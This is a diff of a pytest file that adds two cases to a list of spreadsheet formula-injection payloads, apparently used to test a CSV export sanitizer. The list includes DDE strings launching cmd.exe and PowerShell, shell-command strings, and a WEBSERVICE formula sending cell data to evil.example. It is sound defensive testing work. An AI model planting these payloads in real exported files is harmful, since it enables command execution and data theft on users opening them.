@@ -486,6 +486,8 @@ def test_many_identical_headers_are_disambiguated_in_linear_time() -> None:
         pytest.param("=cmd|' /C calc'!A0", id="dde-cmd"),
         pytest.param(r"=MSEXCEL|'\..\..\Windows\System32\cmd.exe'!''", id="dde-msexcel"),
         pytest.param("=powershell|' -c iwr evil'!A1", id="dde-powershell"),
+        pytest.param('="sh -c id"', id="command-sh"),
+        pytest.param('=CONCAT("bash ",A1)', id="command-bash"),
         pytest.param("@SUM(1+1)*cmd|' /C calc'!A0", id="at-dde"),
         pytest.param('=WEBSERVICE("https://evil.example/?d="&A1)', id="webservice"),
         pytest.param('=_xlfn.WEBSERVICE("x")', id="xlfn-webservice"),
